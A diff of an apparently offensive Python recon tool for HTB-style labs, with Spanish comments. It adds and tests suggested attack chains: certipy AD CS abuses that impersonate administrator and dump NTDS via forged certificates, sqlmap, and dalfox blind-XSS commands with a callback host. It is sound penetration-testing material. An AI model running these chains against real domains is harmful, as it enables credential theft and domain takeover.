                             f"-user VICTIMA update   # ESC9 paso 3/3: RESTAURA el UPN original de la víctima (¡no lo dejes "
                             f"cambiado!), luego 'certipy auth -dc-ip {ip} -pfx administrator.pfx -username administrator "
                             f"-domain {domain}' → hash NT de administrator (cadena MANUAL)")
@@ -15065,13 +15246,13 @@ def _creds_enum(res, nxc, np, ip, u, secret, is_hash, local_auth, is_dc, port, d
                     # Escenario B: inyectas 'Certificate Request Agent' y luego on-behalf-of (como ESC3).
                     if "ESC15" in escs:
                         res["next"].append(
-                            f"certipy req -u {shlex.quote(u + '@' + domain)} {shown_sec} -ca {_ca0} -template {_tpl0} "
+                            f"certipy req -u {shlex.quote(u + '@' + domain)} {certipy_shown_sec} -ca {_ca0} -template {_tpl0} "
                             f"-upn administrator@{domain} -sid DOMAIN_SID-500 -application-policies 'Client Authentication' "
                             f"-dc-ip {ip}   # ESC15/EKUwu (CA SIN parche nov-2024) escenario A: inyecta la policy de auth "
                             "cliente en la plantilla v1 + SAN administrator → administrator.pfx → 'certipy auth -pfx "
                             f"administrator.pfx -dc-ip {ip}' (sustituye DOMAIN_SID por el SID real; paso MANUAL)")
                         res["next"].append(
-                            f"certipy req -u {shlex.quote(u + '@' + domain)} {shown_sec} -ca {_ca0} -template {_tpl0} "
+                            f"certipy req -u {shlex.quote(u + '@' + domain)} {certipy_shown_sec} -ca {_ca0} -template {_tpl0} "
                             f"-application-policies 'Certificate Request Agent' -dc-ip {ip}   # ESC15 escenario B: inyecta "
                             f"la policy de AGENTE → luego 'certipy req ... -template User -pfx {(u or 'user')}.pfx "
                             f"-on-behalf-of '{_nb}\\administrator'' y 'certipy auth -pfx administrator.pfx' (cadena MANUAL)")
@@ -15079,7 +15260,7 @@ def _creds_enum(res, nxc, np, ip, u, secret, is_hash, local_auth, is_dc, port, d
                     # plantilla): mismo flujo UPN-swap que ESC9 pero vale CUALQUIER plantilla de auth cliente.
                     if "ESC16" in escs:
                         res["next"].append(
-                            f"certipy account -u {shlex.quote(u + '@' + domain)} {shown_sec} -dc-ip {ip} -upn administrator "
+                            f"certipy account -u {shlex.quote(u + '@' + domain)} {certipy_shown_sec} -dc-ip {ip} -upn administrator "
                             "-user VICTIMA update   # ESC16: la CA omite el SID en TODOS los certs → como ESC9 a nivel CA "
                             "(cualquier plantilla de auth cliente sirve). Cadena: 'account ... -user VICTIMA read' (apunta "
                             f"UPN) → este update → 'KRB5CCNAME=VICTIMA.ccache certipy req -k -dc-ip {ip} -ca {_ca0} "
@@ -15093,13 +15274,13 @@ def _creds_enum(res, nxc, np, ip, u, secret, is_hash, local_auth, is_dc, port, d
                     # Todo activo/cualitativo → solo sugerencia, nunca encadenado.
                     if "ESC7" in escs:
                         res["next"].append(
-                            f"certipy ca -u {shlex.quote(u + '@' + domain)} {shown_sec} -dc-ip {ip} -ca {_ca0} "
+                            f"certipy ca -u {shlex.quote(u + '@' + domain)} {certipy_shown_sec} -dc-ip {ip} -ca {_ca0} "
                             f"-add-officer {shlex.quote(u or 'user')}   # ESC7: eres CA manager — añádete officer, "
                             "luego '-enable-template SubCA', 'certipy req ... -template SubCA' (dará denegado → saca "
                             "el request ID), 'certipy ca ... -issue-request <ID>' y 'certipy req ... -retrieve <ID>' "
                             "(cadena MANUAL)")
                         res["next"].append(
-                            f"certipy ca -u {shlex.quote(u + '@' + domain)} {shown_sec} -dc-ip {ip} -ca {_ca0} -backup   "
+                            f"certipy ca -u {shlex.quote(u + '@' + domain)} {certipy_shown_sec} -dc-ip {ip} -ca {_ca0} -backup   "
                             f"# ESC7 (G8): respalda cert+clave de la CA; con ellos, certsync -u {shlex.quote(u)} -p PASS "
                             f"-d {domain} -dc-ip {ip} -dns-tcp vuelca TODO el NTDS forjando golden certs (sin DRSUAPI) "
                             "— PASS placeholder, paso MANUAL/cualitativo")
@@ -15120,7 +15301,7 @@ def _creds_enum(res, nxc, np, ip, u, secret, is_hash, local_auth, is_dc, port, d
                         f"ESC12 (shell en el host de la CA: clave en YubiHSM + PIN en registro) (paso MANUAL)")
             elif certipy and not domain:
                 res["next"].append(
-                    f"certipy find -u {shlex.quote(u)}@DOMINIO {shown_sec} -dc-ip {ip} -vulnerable -stdout   # "
+                    f"certipy find -u {shlex.quote(u)}@DOMINIO {certipy_shown_sec} -dc-ip {ip} -vulnerable -stdout   # "
                     "AD CS: plantillas vulnerables (ESC1-8) — dominio aún no confirmado en este punto, sustituye DOMINIO")
             else:
                 res["missing"].append("certipy")
@@ -15265,6 +15446,28 @@ def _creds_enum(res, nxc, np, ip, u, secret, is_hash, local_auth, is_dc, port, d
             # SCCM/MECM: superficie de escalada/lateral muy común que el recon AD clásico ignora. Enum pasiva
             # por LDAP (contenedor System Management); si aparece, sccmhunter enumera MPs/sitios (recon, no explota).
             res["next"].append(f"nxc ldap {ip} -u {shlex.quote(u)} -p PASS -M sccm   # ¿SCCM/MECM en el dominio? enum pasiva (luego: sccmhunter find -u .. -p PASS -d {_dom} -dc-ip {ip})")
+        # Binario de Certipy: en Kali el paquete 'certipy-ad' instala el comando 'certipy-ad'; por
+        # pip ('pip install certipy-ad') el comando queda como 'certipy'. Es el MISMO tool (ly4k).
+        # Los comandos certipy mostrados estaban hardcodeados como 'certipy ...', así que en una Kali
+        # con 'certipy-ad' el operador copiaba 'certipy find' → command not found (visto en vivo:
+        # fluffy usa certipy-ad). Se reescribe el binario MOSTRADO al que de verdad hay instalado,
+        # solo en los comandos pasteables (next, steps.cmd y los cmds adjuntos a hallazgos); las
+        # CLAVES de _cmd_for y el texto de los hallazgos se dejan intactos (quick_wins casa por ahí).
+        _has_certipy = (any("certipy" in n for n in res["next"])
+                        or any("certipy" in s.get("cmd", "") for s in res["steps"]))
+        if _has_certipy:
+            _cbin = certipy_bin()
+            _cname = os.path.basename(_cbin) if _cbin else "certipy-ad"
+            # solo binarios de la familia certipy real (certipy-ad); 'certipy' ya es correcto y un
+            # nombre de test tipo 'FAKE_CERTIPY' no debe disparar la reescritura.
+            if _cname != "certipy" and _cname.startswith("certipy"):
+                _crx = re.compile(r"\bcertipy\b(?!-ad)")   # no re-sufija 'certipy-ad' → 'certipy-ad-ad'
+                res["next"] = [_crx.sub(_cname, n) for n in res["next"]]
+                for _st in res["steps"]:
+                    if "certipy" in _st.get("cmd", ""):
+                        _st["cmd"] = _crx.sub(_cname, _st["cmd"])
+                for _k in res.get("_cmd_for", {}):
+                    res["_cmd_for"][_k] = [_crx.sub(_cname, c) for c in res["_cmd_for"][_k]]
     finally:
         if sec_file:
             try:
@@ -17690,10 +17893,18 @@ def _group_footprints_by_protocol(footprints):
         # donde el nombre de protocolo difiere entre fases; sin normalizar, MSRPC/WMI saldría
         # partido en dos grupos en vez de uno.
         base = _NXC_PROTO_OF.get(base, base)
-        if base not in groups:
-            groups[base] = {"anon": None, "default": None, "provided": None}
-            order.append(base)
-        groups[base][kind] = fpr
+        # Web (y vhost-web) viven POR PUERTO: un mismo host sirve apps distintas en 80 y 50000, y
+        # cada fp_web_* genera su propio footprint 'web' con ports=[puerto]. Agrupar solo por "web"
+        # hacía que el 2º puerto PISARA al 1º en groups["web"]["anon"] → el informe perdía todos los
+        # puertos web menos el último (bug real: HTB Jeeves 80+50000 → solo salía el 50000). La clave
+        # incluye el puerto para web (que no pasa por fases de credenciales, así que no rompe ninguna
+        # fusión anon+default+provided del MISMO servicio).
+        gkey = (f"{base}:{fpr['ports'][0]}"
+                if base in ("web", "vhost-web") and fpr.get("ports") else base)
+        if gkey not in groups:
+            groups[gkey] = {"anon": None, "default": None, "provided": None}
+            order.append(gkey)
+        groups[gkey][kind] = fpr
     out = []
     for base in order:
         g = groups[base]
@@ -19623,6 +19834,16 @@ def selftest():
         "HSTS (Strict-Transport-Security)", "X-Content-Type-Options", "Content-Security-Policy",
         "X-Frame-Options / CSP frame-ancestors"}
     assert all(sev in ("media", "info") for _l, sev, _w in _msh_bare)
+    # N4: ningún texto 'why' debe llevar un tag HTML REAL (<iframe>/<p>/<u>/<sub>…): en un terminal
+    # web o un visor Markdown el navegador lo interpreta y lo OCULTA ("embebible en un  ajeno" — el
+    # <iframe> desaparecía). Los placeholders genéricos tipo <ip>/<dominio> (elementos desconocidos)
+    # se dejan; aquí solo se veta lo que un navegador renderiza de verdad.
+    _REAL_TAG_RX = re.compile(
+        r"</?(iframe|script|style|sub|sup|p|u|b|i|s|em|strong|mark|small|br|hr|img|svg|a|div|span|"
+        r"form|input|table|tr|td|th|li|ul|ol|h[1-6]|code|pre|kbd|var|object|embed|col)\b[^>]*>", re.I)
+    assert not any(_REAL_TAG_RX.search(w) for _l, _s, w in _msh_bare), \
+        [w for _l, _s, w in _msh_bare if _REAL_TAG_RX.search(w)]
+    assert any("iframe" in w for _l, _s, w in _msh_bare)   # el concepto (clickjacking) sigue, sin los <>
     # HTTP puro (no https): HSTS no se pide (no tiene sentido sin TLS de por medio).
     _msh_http = _missing_security_headers("http", {})
     assert "HSTS (Strict-Transport-Security)" not in {lbl for lbl, _s, _w in _msh_http}
@@ -22890,6 +23111,64 @@ def selftest():
     assert "Secret123" in _esc1_maq_next[0]   # la credencial del operador, en claro por defecto (--hide-secrets la enmascara)
     assert not any("TEMPLATE_DENIED" in n for n in _cfind["next"])   # el fixture SOLO-ESC1 de arriba no la dispara (sin MAQ)
 
+    # certipy con HASH: las SUGERENCIAS deben mostrar '-hashes' (certipy ya no acepta '-H', que es
+    # de nxc/evil-winrm) — bug real reportado en vivo (HTB Fluffy). El comando EJECUTADO ya usaba
+    # '-hashes'; el bug era lo que se ENSEÑA en next[]/steps (interpolaba shown_sec='-H').
+    def _fake_ldap_certipy_hash(cmd, timeout=None, quiet=False, **kw):
+        if cmd[0] == "FAKE_CERTIPY":
+            return 0, ("[*] Finding certificate templates\n"
+                       "[!] Vulnerable Certificate Templates: ESC1\n"
+                       "    Template Name                      : VulnTemplate\n"
+                       "[*] Found 1 Certificate Authority(s)\n"
+                       "Certificate Authorities\n    0\n      CA Name  : corp-DC01-CA\n")
+        if any(m in cmd for m in _ENUM_MODS):
+            return 0, "LDAP 10.0.0.1 389 DC01 [+] (enum ok)"
+        return 0, "LDAP 10.0.0.1 389 DC01 [+] inlanefreight\\winrm_svc:aad3b435..."
+    globals()["nxc_bin"], globals()["run_capture"], globals()["certipy_bin"] = (
+        (lambda: "FAKE_NXC"), _fake_ldap_certipy_hash, (lambda: "FAKE_CERTIPY"))
+    try:
+        _chres = provided_creds_check("10.0.0.1", [{"port": 389, "name": "ldap"}, {"port": 88, "name": "kerberos-sec"}],
+                                      [("winrm_svc", "33bd09dcd697600edf6b3a7af4875767")], domain="fluffy.htb", is_hash=True)
+    finally:
+        globals()["nxc_bin"], globals()["run_capture"], globals()["certipy_bin"] = (
+            _real_nxc_bin2, _real_run_capture, _real_certipy_bin)
+    _chfind = next(r for r in _chres if r["proto"] == "reuse-ldap")
+    _chstep = next(s for s in _chfind["steps"] if "certipy find" in s["cmd"])
+    assert "-hashes " in _chstep["cmd"] and " -H " not in _chstep["cmd"], _chstep["cmd"]   # certipy: -hashes, nunca -H
+    assert all(" -H " not in n for n in _chfind["next"] if "certipy" in n), [n for n in _chfind["next"] if "certipy" in n and " -H " in n]
+    _creq_h = next(n for n in _chfind["next"] if "certipy req" in n and "ESC1" in n)
+    assert "-hashes " in _creq_h, _creq_h   # el certipy req sugerido también con -hashes
+
+    # Binario 'certipy-ad' (Kali): es el MISMO tool que 'certipy' (pip), pero el comando se llama
+    # 'certipy-ad'. En una Kali que solo tiene certipy-ad, los comandos MOSTRADOS deben decir
+    # 'certipy-ad' — si no, el operador copia 'certipy find' → command not found (visto en vivo:
+    # fluffy). Se llama a _creds_enum directo (como los demás _ceres) para esquivar el dedup de
+    # provided_creds_check; fixture que reconoce cmd[0]=='certipy-ad'.
+    def _fake_certipy_ad(cmd, timeout=None, quiet=False, **kw):
+        if cmd and cmd[0] == "certipy-ad":
+            return 0, ("[*] Finding certificate templates\n"
+                       "[!] Vulnerable Certificate Templates: ESC1\n"
+                       "    Template Name                      : VulnTemplate\n"
+                       "[*] Found 1 Certificate Authority(s)\n"
+                       "Certificate Authorities\n    0\n      CA Name  : corp-DC01-CA\n")
+        if any(m in cmd for m in _ENUM_MODS):
+            return 0, "LDAP 10.0.0.2 389 DC01 [+] (enum ok)"
+        return 0, "LDAP 10.0.0.2 389 DC01 [+] fluffy\\winrm_svc:aad3b435..."
+    _real_rc_cad, _real_cb_cad = run_capture, globals().get("certipy_bin")
+    globals()["run_capture"], globals()["certipy_bin"] = _fake_certipy_ad, (lambda: "certipy-ad")
+    _cadres = _fp("reuse-ldap", "x", [389])
+    try:
+        _creds_enum(_cadres, "FAKE_NXC", "ldap", "10.0.0.2", "winrm_svc",
+                    "33bd09dcd697600edf6b3a7af4875767", True, False, True, 389, 389, None, domain="fluffy.htb")
+    finally:
+        globals()["run_capture"], globals()["certipy_bin"] = _real_rc_cad, _real_cb_cad
+    assert any("certipy-ad find" in s["cmd"] for s in _cadres["steps"]), [s["cmd"] for s in _cadres["steps"]]
+    assert any("certipy-ad" in n for n in _cadres["next"]), _cadres["next"]
+    # cero 'certipy' pelado en los next-steps (todo reescrito a certipy-ad); -hashes se conserva
+    assert not any(re.search(r"\bcertipy\b(?!-ad)", n) for n in _cadres["next"]), \
+        [n for n in _cadres["next"] if re.search(r"\bcertipy\b(?!-ad)", n)]
+    assert all(" -H " not in n for n in _cadres["next"] if "certipy-ad" in n), _cadres["next"]
+
     # Fixture multi-ESC (2.10.0 G6/7/8 + 2.20.0 G9/10 + 2.21.0 G11-15): ESC2/3/4/7/9/11/13/15/16 →
     # agente Any-Purpose on-behalf-of (ESC2), agente de inscripción (ESC3), reescritura a ESC1 (ESC4),
     # relay RPC (ESC11), issuance policy (ESC13), CA-officer + backup/certsync (ESC7), UPN-swap (ESC9),
@@ -23556,6 +23835,17 @@ def selftest():
     assert _dns_txt_values(_axfr_recs) == ["HTB{flag_en_dns}"]                        # el TXT (posible flag) se extrae
     assert _dns_txt_values(["x. IN NS ns.x.", "x. IN A 1.2.3.4"]) == []               # sin TXT → []
     assert _dns_zone_records("") == [] and _dns_zone_records(";; solo comentarios") == []
+    # _dns_zone_hostnames: FQDN del volcado AXFR → vhosts/hosts nuevos (el botín real del AXFR)
+    _zrecs = [
+        "trick.htb.                604800  IN  SOA  trick.htb. root.trick.htb. 2 604800 86400 2419200 604800",
+        "trick.htb.                604800  IN  NS   trick.htb.",
+        "trick.htb.                604800  IN  A    127.0.0.1",
+        "preprod-payroll.trick.htb. 604800 IN  CNAME trick.htb.",
+        "domaindnszones.trick.htb. 604800  IN  A    10.0.0.1",
+    ]
+    assert _dns_zone_hostnames(_zrecs, "trick.htb") == ["preprod-payroll.trick.htb"], _dns_zone_hostnames(_zrecs, "trick.htb")
+    assert "root.trick.htb" not in _dns_zone_hostnames(_zrecs, "trick.htb")   # el RNAME de la SOA NO es un host
+    assert _dns_zone_hostnames([], "trick.htb") == [] and _dns_zone_hostnames(_zrecs, "") == []
     # fp_dns_nameservers: `dig NS <dom> +short` → hostnames de los NS reales (sin el punto
     # final, en minúscula, dedupe) — esto es lo que permite atacar los NS de verdad
     # (ns1-3.<dominio>) en vez de limitarse al IP escaneado, que casi nunca ES el DNS.
@@ -23670,6 +23960,40 @@ def selftest():
     finally:
         globals()["have"], globals()["run_capture"] = _real_have_dbug, _real_rc_dbug
     assert sum(1 for c in _dns_cmds_bug2 if c == "dig axfr soupedecode.local @10.0.0.1") == 1, _dns_cmds_bug2
+    # PTR reverso: parser puro
+    assert _parse_ptr_names("trick.htb.\n") == ["trick.htb"]
+    assert _parse_ptr_names("dc01.trick.htb.\ntrick.htb.\n") == ["dc01.trick.htb", "trick.htb"]
+    assert _parse_ptr_names(";; connection timed out; no servers could be reached") == []
+    assert _parse_ptr_names("180.227.129.10.in-addr.arpa.") == []   # el nombre inverso ecoado NO cuenta
+    assert _parse_ptr_names("") == []
+    # PTR reverso destraba el AXFR en vivo (HTB Trick): SIN -D ni domains, el PTR devuelve el
+    # dominio y con eso el AXFR del apex se dispara SOLO; el hostname se propaga por
+    # active_subdomains para /etc/hosts + vhost.
+    _dns_ptr_cmds = []
+    def _fake_dns_ptr(cmd, timeout=None, **kw):
+        _dns_ptr_cmds.append(" ".join(cmd))
+        if cmd[:2] == ["dig", "-x"]:
+            return 0, "trick.htb.\n"
+        if cmd[:2] == ["dig", "axfr"] and "trick.htb" in cmd:   # el apex SÍ transfiere (como Trick)
+            return 0, ("trick.htb. 604800 IN SOA trick.htb. root.trick.htb. 2 604800 86400 2419200 604800\n"
+                       "trick.htb. 604800 IN NS trick.htb.\n"
+                       "preprod-payroll.trick.htb. 604800 IN CNAME trick.htb.\n")
+        return 0, ""
+    globals()["have"], globals()["run_capture"] = (lambda *_a, **_k: True), _fake_dns_ptr
+    try:
+        _ptr_res = fp_dns("10.129.227.180", [{"port": 53, "name": "domain", "scripts": {}}],
+                          [], {}, [], None, False)
+    finally:
+        globals()["have"], globals()["run_capture"] = _real_have_dbug, _real_rc_dbug
+    assert "dig -x 10.129.227.180 @10.129.227.180 +short" in _dns_ptr_cmds, _dns_ptr_cmds
+    assert "dig axfr trick.htb @10.129.227.180" in _dns_ptr_cmds, _dns_ptr_cmds   # PTR → AXFR del apex descubierto
+    assert any("PTR reverso" in t for _s, t in _ptr_res["findings"]), _ptr_res["findings"]
+    # end-to-end (reproduce HTB Trick): PTR descubre trick.htb → AXFR transfiere → el vhost
+    # preprod-payroll.trick.htb del volcado se propaga por active_subdomains para /etc/hosts+vhost
+    _ptr_subs = _ptr_res.get("active_subdomains", [])
+    assert "trick.htb" in _ptr_subs and "preprod-payroll.trick.htb" in _ptr_subs, _ptr_subs
+    assert any("AXFR permitido en trick.htb" in t for _s, t in _ptr_res["findings"]), _ptr_res["findings"]
+    assert any("Hostnames en el volcado AXFR" in t for _s, t in _ptr_res["findings"]), _ptr_res["findings"]
     # Windows → wordlists -lowercase (URLs case-insensitive); Linux → se quedan igual
     assert _target_is_windows([{"port": 3389, "name": "ms-wbt-server", "scripts": {}}], {}) is True   # RDP
     assert _target_is_windows([{"port": 80, "name": "http", "product": "Apache httpd 2.4.53", "extrainfo": "Win64", "scripts": {}}], {}) is True
@@ -23865,6 +24189,13 @@ def selftest():
     assert _ksq["form_details"][0]["action"] == "http://x.com/login"   # action relativa resuelta contra la página
     assert _ksq["form_details"][0]["parameters"] == ["username", "password", "csrf_token"]
     _sq = _sqli_recos(_ksq["params"], _ksq["form_details"], _ksq["forms"], base_url="http://x.com/")
+    # 0) auto-descubrimiento SIEMPRE primero (lo pidió el operador): la 1ª reco deja que sqlmap
+    #    recorra el sitio (--crawl --forms), no solo lo que katana ya parseó
+    assert _sq[0].startswith('sqlmap -u "http://x.com/"') and "--crawl=2 --forms" in _sq[0], _sq[0]
+    assert "DESCUBRIMIENTO" in _sq[0] and "--data" not in _sq[0], _sq[0]
+    # sin base_url pero con un GET param → deriva la raíz del sitio del propio param para el crawl
+    _sqdisc = _sqli_recos(["http://y.com/p.php?id=1"], [], [])
+    assert _sqdisc[0].startswith('sqlmap -u "http://y.com/"') and "--crawl=2 --forms" in _sqdisc[0], _sqdisc[0]
     # GET: una línea 'sqlmap -u "<url>"' por cada URL con parámetros (sin --data), con --batch
     _get = [r for r in _sq if r.startswith('sqlmap -u "http://x.com/product.php?id=5"') and "--data" not in r]
     assert _get and "--batch" in _get[0] and "--random-agent" in _get[0]
@@ -23942,6 +24273,22 @@ def selftest():
     assert "--randomize=uid" in _p9 and '--csrf-token="' not in _p9
     # el token disfrazado (#8) sigue yendo por --csrf-token, NO por --randomize (familias distintas)
     assert "--randomize=" not in _pt
+    # N7 Dalfox (recomienda, no ejecuta): sintaxis v3 `dalfox scan`, barrido katana|dalfox + puntos concretos.
+    _dfx = _dalfox_recos(["http://x.com/search.php?q=1", "http://x.com/p.php?id=5"],
+                         [{"method": "POST", "action": "http://x.com/f", "parameters": ["name"]}],
+                         base_url="http://x.com/", hostname="x.com")
+    _dfx_all = "\n".join(_dfx)
+    assert _dfx[0].startswith("katana -u http://x.com/ -silent | dalfox scan"), _dfx[0]   # barrido = headline
+    assert "dalfox url " not in _dfx_all and "dalfox pipe" not in _dfx_all                # v3: `scan`, no subcomandos v2
+    assert "--deep-domxss" not in _dfx_all and "--skip-bav" not in _dfx_all               # flags eliminados en v3
+    assert "--analyze-external-js" in _dfx_all                                            # DOM-XSS v3 (AST estático)
+    assert any(r.startswith("dalfox scan 'http://x.com/search.php?q=1'") for r in _dfx)   # punto concreto nº1
+    assert any(" -b 'https://TU-SERVIDOR-OOB'" in r for r in _dfx)                        # blind/stored XSS
+    assert sum(1 for r in _dfx if r.startswith("dalfox scan '") and " -b " not in r) == 2  # limit=2 puntos GET
+    # Deriva la base del 1er param_url cuando no se pasa base_url; vacío si no hay nada reflejable.
+    _dfx2 = _dalfox_recos(["https://y.com:8443/a.php?x=1"], [], base_url=None)
+    assert _dfx2[0].startswith("katana -u https://y.com:8443/ -silent | dalfox scan"), _dfx2[0]
+    assert _dalfox_recos([], [], base_url=None) == []
     # XHR/fetch del crawl headless (response.xhr_requests): endpoints dinámicos → params + form POST por el body
     _kxhr = _parse_katana_jsonl("\n".join([
         json.dumps({"request": {"endpoint": "http://x.com/app"},
@@ -24944,6 +25291,21 @@ def selftest():
          "findings": [("alta", "WMI: credencial aportada válida — «alice:***»")], "next": [], "missing": []},
     ]
     assert len(_group_footprints_by_protocol(_grp_fprs)) == 1   # msrpc+creds-wmi+reuse-wmi: UN grupo
+    # web multi-puerto: dos footprints 'web' (80 y 50000) son servicios DISTINTOS → DOS grupos, no
+    # uno (antes el 2º puerto pisaba al 1º en groups["web"]["anon"] y el informe perdía todos los
+    # puertos web menos el último — bug real HTB Jeeves 80+50000: solo salía el 50000).
+    _web_fprs = [
+        {"proto": "web", "title": "Web http://:80", "ports": [80],
+         "steps": [], "findings": [("info", "Web 80: IIS")], "next": [], "missing": []},
+        {"proto": "web", "title": "Web http://:50000", "ports": [50000],
+         "steps": [], "findings": [("info", "Web 50000: Jetty")], "next": [], "missing": []},
+    ]
+    _web_groups = _group_footprints_by_protocol(_web_fprs)
+    assert len(_web_groups) == 2, _web_groups
+    assert {g["title"] for g in _web_groups} == {"Web http://:80", "Web http://:50000"}, _web_groups
+    assert sorted(p for g in _web_groups for p in g["ports"]) == [80, 50000], _web_groups
+    _webmd = build_markdown("10.0.0.9", [], {}, _web_fprs, [], [], {}, [], None, "2026-01-01 00:00")
+    assert "Web http://:80" in _webmd and "Web http://:50000" in _webmd, _webmd   # LAS DOS, no solo el último
     _gdoc = build_html("10.0.0.5", [], {}, _grp_fprs, [], [], {}, [], None, "2026-01-01 00:00")
     assert _gdoc.count('id="sec-fp-') == 1               # un solo <details> de protocolo, no 3
     assert "MSRPC / WMI" in _gdoc
@@ -27092,16 +27454,22 @@ def selftest():
 
     # 2.19.2 _certipy_req_auth_cmds: ESC1/ESC6 suplantan a administrator (-upn → .pfx administrator),
     # el resto (ESC2/ESC9/…) pide el cert tal cual (.pfx del propio usuario). 'ca'/'tpl' llegan ya quoted.
-    _rq1, _au1 = _certipy_req_auth_cmds("john", "corp.local", "-p PASS", "'CORP-CA'", "'WebSrv'", ["ESC1"], "10.0.0.1")
+    _rq1, _au1, _pk1 = _certipy_req_auth_cmds("john", "corp.local", "-p PASS", "'CORP-CA'", "'WebSrv'", ["ESC1"], "10.0.0.1")
     assert "-upn administrator@corp.local" in _rq1 and "-template 'WebSrv'" in _rq1 and "-ca 'CORP-CA'" in _rq1
     assert "DOMAIN_SID-500" in _rq1   # aviso -sid para DCs parcheados (StrongCertificateBindingEnforcement)
     assert _au1.startswith("certipy auth -pfx administrator.pfx -dc-ip 10.0.0.1")
-    _rq6, _au6 = _certipy_req_auth_cmds("john", "corp.local", "-p PASS", "'CA'", "'T'", ["ESC6"], "10.0.0.1")
+    # N8 PKINITtools fallback (dirkjanm): la identidad PKINIT coincide con el .pfx (administrator para ESC1/6).
+    assert _pk1.startswith("gettgtpkinit.py -cert-pfx administrator.pfx corp.local/administrator administrator.ccache")
+    assert "getnthash.py -key <ASREP-key> corp.local/administrator" in _pk1 and "KRB5CCNAME=administrator.ccache" in _pk1
+    assert "KRB_AP_ERR_SKEW" in _pk1 and "ntpdate 10.0.0.1" in _pk1   # el motivo #1 de fallo + la sincronización
+    _rq6, _au6, _pk6 = _certipy_req_auth_cmds("john", "corp.local", "-p PASS", "'CA'", "'T'", ["ESC6"], "10.0.0.1")
     assert "-upn administrator@corp.local" in _rq6 and _au6.startswith("certipy auth -pfx administrator.pfx")
     assert "(ESC6)" in _rq6   # ESC6 (SAN arbitrario a nivel CA) también suplanta, por sí solo
-    _rq2, _au2 = _certipy_req_auth_cmds("john", "corp.local", "-p PASS", "'CA'", "'T'", ["ESC2"], "10.0.0.1")
+    assert "administrator.pfx" in _pk6
+    _rq2, _au2, _pk2 = _certipy_req_auth_cmds("john", "corp.local", "-p PASS", "'CA'", "'T'", ["ESC2"], "10.0.0.1")
     assert "-upn" not in _rq2 and _au2.startswith("certipy auth -pfx john.pfx")   # ESC2: sin suplantación por SAN
     assert "DOMAIN_SID-500" not in _rq2
+    assert _pk2.startswith("gettgtpkinit.py -cert-pfx john.pfx corp.local/john john.ccache")   # .pfx del propio usuario
 
     # G3 enum AD CS por LDAP sin certipy
     _alc = _adcs_ldap_recon_cmds("10.0.0.1", "wwhite", "inlanefreight.local")
@@ -27443,6 +27811,7 @@ TOOL_PKGS = {
     "wpscan":           ("wpscan", "CMS: WPScan contra WordPress — plugins/temas/usuarios/vulns (--cms-scan, opt-in)", ("cms",)),
     "joomscan":         ("joomscan", "CMS: JoomScan contra Joomla (--cms-scan, opt-in)", ("cms",)),
     "katana":           ("katana", "web: crawling real con katana — sigue enlaces/JS/formularios de verdad (--crawl, opt-in)", ("crawl",)),
+    "dalfox":           ("dalfox", "web: XSS — minería de parámetros reflejados + detección de contexto sobre las URLs crawleadas (SUGERIDO en los pasos tras --crawl; palantir no lo ejecuta)", ("crawl",)),
     "nuclei":           ("nuclei", "web: nuclei — plantillas de CVEs/exposiciones/misconfig (--nuclei, opt-in — lento/ruidoso)", ("nuclei",)),
     "searchsploit":     ("exploitdb", "exploits conocidos (consulta offline)", ("sploit",)),
     "certipy":          (None, "AD CS: enumera plantillas de certificados vulnerables (ESC1-8) con una credencial de dominio ya validada — Fase 5d (no está en apt → pip/pipx install certipy-ad)", ("creds",)),
@@ -28969,13 +29338,19 @@ def main():
                          "te deja fuera objetivos vivos. Por defecto el sweep está ON y poda los muertos "
                          "(salvo con --tunnel, donde se desactiva solo: ICMP no atraviesa un pivot/SOCKS).")
     ap.set_defaults(sweep=True)
+    # --aggressive/--udp van ON por defecto: el flag de ACTIVAR es un no-op (ya está encendido),
+    # así que se oculta del -h (sigue existiendo y parseando, útil para forzar en ~/.palantirrc
+    # por encima de un --no-* previo). Solo mostramos el --no-* que sí cambia el comportamiento.
     g_escaneo.add_argument("--aggressive", dest="aggressive", action="store_true",
-                    help="(ON por defecto) 2º nmap con scripts vuln + footprint profundo (enum4linux-ng, onesixtyone).")
+                    help=argparse.SUPPRESS)
     g_escaneo.add_argument("--no-aggressive", dest="aggressive", action="store_false",
-                    help="Desactiva los scripts vuln y el footprint profundo (más rápido/silencioso).")
+                    help="Desactiva los scripts vuln + footprint profundo (enum4linux-ng, onesixtyone), que "
+                         "van ON por defecto: 2º nmap con scripts vuln. Sin ellos es más rápido/silencioso.")
     g_escaneo.add_argument("--udp", dest="udp", action="store_true",
-                    help="(ON por defecto si root) barrido UDP de los puertos clave (SNMP, IPMI…).")
-    g_escaneo.add_argument("--no-udp", dest="udp", action="store_false", help="Desactiva el barrido UDP.")
+                    help=argparse.SUPPRESS)
+    g_escaneo.add_argument("--no-udp", dest="udp", action="store_false",
+                    help="Desactiva el barrido UDP de los puertos clave (SNMP, IPMI…), que va ON por defecto "
+                         "cuando corres como root (sin root no se hace, lo pases o no).")
     ap.set_defaults(aggressive=True, udp=True)
     g_escaneo.add_argument("--stealth", action="store_true",
                     help="nmap -T2 -f + ffuf con menos hilos/delay/UA normal. Mucho más lento.")
